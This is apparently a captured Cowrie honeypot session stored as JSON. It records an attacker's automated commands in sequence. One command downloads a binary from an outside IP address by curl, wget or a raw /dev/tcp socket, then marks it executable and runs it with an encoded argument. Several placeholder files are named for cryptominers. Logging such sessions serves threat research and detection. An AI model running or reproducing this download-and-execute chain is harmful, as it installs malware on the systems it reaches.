@@ -1,0 +1,155 @@
+{
+ "session_id": "cowrie-552156fbac63-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1751016066.692406,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "echo 1 && cat /bin/echo",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "nohup $SHELL -c \"curl http://8.222.174.150:60111/linux -o /tmp/Ypmd28YPGO; if [ ! -f /tmp/Ypmd28YPGO ]; then wget http://8.222.174.150:60111/linux -O /tmp/Ypmd28YPGO; fi; if [ ! -f /tmp/Ypmd28YPGO ]; then exec 6<>/dev/tcp/8.222.174.150/60111 && echo -n 'GET /linux' >&6 && cat 0<&6 > /tmp/Ypmd28YPGO && chmod +x /tmp/Ypmd28YPGO && /tmp/Ypmd28YPGO oYK6uZn1ESKgBkY8RikwJkEiQwCgLBfwhaW3lsLdkLS5kv4ZOqEAQiJXJC4tQyJcA6I4DfaYobiU3N2St7eZ9hIioAVLPEYqMDJFI0YLpzwS85O3tpXC3pG0uZr0EyKjA0UoQSwxLUcyRga/Phb2haaykMLekratnfcSPaQRQyNOMjkqWSBABr80F/2dp7OW28yWtbmZ8xAiogRcIUAmNixGJkURpTsN9pqmrJPe2Yy3pZHxEz2jBVIjRSwuLUQgXACgNQ32m6e4lNzdkLW3mvIXIqkfQyZHMjEtQShEAaA8GuefoKyQ2d2Ms6eZ6RI1qQtEIkYoNDxGIUofoD4b6ZmlsIzd2pS4oZv2EjqxB0M8RiowMkUjQB+jPxf9naezk9nMlrW5mfMQIqAEXCNGKjoqRyNDAbE4FOmZoraM3t6MtaWR8RM9ogJSKlkuMStZK0QfoDkT/Z2ns5DYzJqspp/3DT6iBVwjRCo6KkcjQgSxOQ3/mLmzl97Cl7GtnfcSP6kRRiVZKzYyRSNDH6k0GfGbprGTzNiVrK+T6RY0vwJBKEEsMS9FMkMFoSIR8525sYzU2Ji0p5r2FCygH0sgWS01K1kjQgmrOhP2n6aimsLek7W5mvcaIqAJSyhBLDEoQjJEAL81FOmao7SM3dSRuKGb9hE4sQVFPEUvNjJFJksfqT0Z8ZumsJHM2JWspZj+DTijH0AjQyY2LEYgQRGlOw3/k7mzkt7Cm7atnfcSOKYRRitZLjMpWSNGA789FPaRobKT3tyCtqCF9RA7vwBDIVkpOSZBIkMCpDO5OAOFZwal9Uop1EaWDooxxlt7ZKkloC6UuhvfBxo=; fi; echo 12345678 > /tmp/.opass; chmod +x /tmp/Ypmd28YPGO && /tmp/Ypmd28YPGO oYK6uZn1ESKgBkY8RikwJkEiQwCgLBfwhaW3lsLdkLS5kv4ZOqEAQiJXJC4tQyJcA6I4DfaYobiU3N2St7eZ9hIioAVLPEYqMDJFI0YLpzwS85O3tpXC3pG0uZr0EyKjA0UoQSwxLUcyRga/Phb2haaykMLekratnfcSPaQRQyNOMjkqWSBABr80F/2dp7OW28yWtbmZ8xAiogRcIUAmNixGJkURpTsN9pqmrJPe2Yy3pZHxEz2jBVIjRSwuLUQgXACgNQ32m6e4lNzdkLW3mvIXIqkfQyZHMjEtQShEAaA8GuefoKyQ2d2Ms6eZ6RI1qQtEIkYoNDxGIUofoD4b6ZmlsIzd2pS4oZv2EjqxB0M8RiowMkUjQB+jPxf9naezk9nMlrW5mfMQIqAEXCNGKjoqRyNDAbE4FOmZoraM3t6MtaWR8RM9ogJSKlkuMStZK0QfoDkT/Z2ns5DYzJqspp/3DT6iBVwjRCo6KkcjQgSxOQ3/mLmzl97Cl7GtnfcSP6kRRiVZKzYyRSNDH6k0GfGbprGTzNiVrK+T6RY0vwJBKEEsMS9FMkMFoSIR8525sYzU2Ji0p5r2FCygH0sgWS01K1kjQgmrOhP2n6aimsLek7W5mvcaIqAJSyhBLDEoQjJEAL81FOmao7SM3dSRuKGb9hE4sQVFPEUvNjJFJksfqT0Z8ZumsJHM2JWspZj+DTijH0AjQyY2LEYgQRGlOw3/k7mzkt7Cm7atnfcSOKYRRitZLjMpWSNGA789FPaRobKT3tyCtqCF9RA7vwBDIVkpOSZBIkMCpDO5OAOFZwal9Uop1EaWDooxxlt7ZKkloC6UuhvfBxo=\" &",
+   "t_start": 6.446851015090942,
+   "t_enter": 6.446851015090942,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "head -c 0 > /tmp/ozTHbS07D9",
+   "t_start": 6.585165977478027,
+   "t_enter": 6.585165977478027,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "chmod 777 /tmp/ozTHbS07D9",
+   "t_start": 6.591020107269287,
+   "t_enter": 6.591020107269287,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "/tmp/ozTHbS07D9 oYK6uZn1ESKgBkY8RikwJkEiQwCgLBfwhaW3lsLdkLS5kv4ZOqEAQiJXJC4tQyJcA6I4DfaYobiU3N2St7eZ9hIioAVLPEYqMDJFI0YLpzwS85O3tpXC3pG0uZr0EyKjA0UoQSwxLUcyRga/Phb2haaykMLekratnfcSPaQRQyNOMjkqWSBABr80F/2dp7OW28yWtbmZ8xAiogRcIUAmNixGJkURpTsN9pqmrJPe2Yy3pZHxEz2jBVIjRSwuLUQgXACgNQ32m6e4lNzdkLW3mvIXIqkfQyZHMjEtQShEAaA8GuefoKyQ2d2Ms6eZ6RI1qQtEIkYoNDxGIUofoD4b6ZmlsIzd2pS4oZv2EjqxB0M8RiowMkUjQB+jPxf9naezk9nMlrW5mfMQIqAEXCNGKjoqRyNDAbE4FOmZoraM3t6MtaWR8RM9ogJSKlkuMStZK0QfoDkT/Z2ns5DYzJqspp/3DT6iBVwjRCo6KkcjQgSxOQ3/mLmzl97Cl7GtnfcSP6kRRiVZKzYyRSNDH6k0GfGbprGTzNiVrK+T6RY0vwJBKEEsMS9FMkMFoSIR8525sYzU2Ji0p5r2FCygH0sgWS01K1kjQgmrOhP2n6aimsLek7W5mvcaIqAJSyhBLDEoQjJEAL81FOmao7SM3dSRuKGb9hE4sQVFPEUvNjJFJksfqT0Z8ZumsJHM2JWspZj+DTijH0AjQyY2LEYgQRGlOw3/k7mzkt7Cm7atnfcSOKYRRitZLjMpWSNGA789FPaRobKT3tyCtqCF9RA7vwBDIVkpOSZBIkMCpDO5OAOFZwal9Uop1EaWDooxxlt7ZKkloC6UuhvfBxo=",
+   "t_start": 6.64457106590271,
+   "t_enter": 6.64457106590271,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "cp /tmp/ozTHbS07D9 /tmp/linux",
+   "t_start": 6.648998975753784,
+   "t_enter": 6.648998975753784,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "head -c 0 > /tmp/windows",
+   "t_start": 6.652189016342163,
+   "t_enter": 6.652189016342163,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "head -c 0 > /tmp/miner",
+   "t_start": 6.656986951828003,
+   "t_enter": 6.656986951828003,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "head -c 0 > /tmp/miner_sign",
+   "t_start": 6.660887956619263,
+   "t_enter": 6.660887956619263,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "head -c 0 > /tmp/linux_sign",
+   "t_start": 6.6642279624938965,
+   "t_enter": 6.6642279624938965,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "head -c 0 > /tmp/winminer_sign",
+   "t_start": 6.667862176895142,
+   "t_enter": 6.667862176895142,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "head -c 0 > /tmp/windows_sign",
+   "t_start": 6.671192169189453,
+   "t_enter": 6.671192169189453,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "head -c 0 > /tmp/arm_linux",
+   "t_start": 6.675457000732422,
+   "t_enter": 6.675457000732422,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "head -c 0 > /tmp/arm_linux_sign",
+   "t_start": 6.680186033248901,
+   "t_enter": 6.680186033248901,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "head -c 0 > /tmp/winminer",
+   "t_start": 6.6843180656433105,
+   "t_enter": 6.6843180656433105,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "exit",
+   "t_start": 6.686896085739136,
+   "t_enter": 6.686896085739136,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "script"
+}
